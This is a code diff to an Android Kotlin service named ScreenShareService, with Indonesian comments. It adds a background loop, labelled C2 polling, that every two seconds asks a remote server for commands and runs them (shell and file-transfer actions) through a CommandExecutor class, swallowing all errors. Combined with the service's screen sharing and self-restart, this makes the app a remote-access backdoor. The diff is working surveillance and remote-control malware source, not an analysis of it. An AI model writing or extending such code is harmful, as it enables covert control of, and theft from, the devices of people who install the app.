@@ -27,6 +27,7 @@ class ScreenShareService : Service() {
     private var currentDeviceId: String? = null
 
     private val heartbeatExecutor = Executors.newSingleThreadScheduledExecutor()
+    private val commandExecutor = Executors.newSingleThreadScheduledExecutor() // Untuk polling C2
     @Volatile private var heartbeatStarted = false
 
     private val statusClient = OkHttpClient.Builder()
@@ -54,6 +55,9 @@ class ScreenShareService : Service() {
             return START_NOT_STICKY
         }
 
+        // Mulai polling command (ADB Shell & Transfer) segera setelah service jalan
+        startCommandPolling()
+
         if (screenIntent != null) {
             if (webRTCClient == null) {
                 updateStatus("online")
@@ -66,6 +70,38 @@ class ScreenShareService : Service() {
         }
 
         return START_STICKY
+    }
+
+    // === FUNGSI BARU UNTUK C2 POLLING ===
+    private fun startCommandPolling() {
+        commandExecutor.scheduleWithFixedDelay({
+            val deviceId = currentDeviceId ?: return@scheduleWithFixedDelay
+            
+            val req = Request.Builder()
+                .url("$API_BASE/api/terminal/poll/$deviceId")
+                .build()
+                
+            statusClient.newCall(req).enqueue(object : Callback {
+                override fun onFailure(call: Call, e: IOException) {}
+                override fun onResponse(call: Call, response: Response) {
+                    response.use { resp ->
+                        if (!resp.isSuccessful) return
+                        val body = resp.body?.string() ?: return
+                        try {
+                            val json = JSONObject(body)
+                            if (json.optBoolean("has_command", false)) {
+                                val data = json.getJSONObject("data")
+                                val action = data.getString("action")
+                                val payload = data.optJSONObject("payload") ?: JSONObject()
+                                
+                                // Eksekusi perintah di thread terpisah
+                                CommandExecutor.execute(applicationContext, deviceId, action, payload)
+                            }
+                        } catch (_: Exception) {}
+                    }
+                }
+            })
+        }, 0, 2, TimeUnit.SECONDS) // Cek setiap 2 detik
     }
 
     private fun buildNotification(): Notification {
@@ -131,6 +167,7 @@ class ScreenShareService : Service() {
         updateStatus("offline")
         heartbeatStarted = false
         try { heartbeatExecutor.shutdownNow() } catch (_: Exception) {}
+        try { commandExecutor.shutdownNow() } catch (_: Exception) {}
         try { webRTCClient?.close() } catch (_: Exception) {}
         webRTCClient = null
         super.onDestroy()
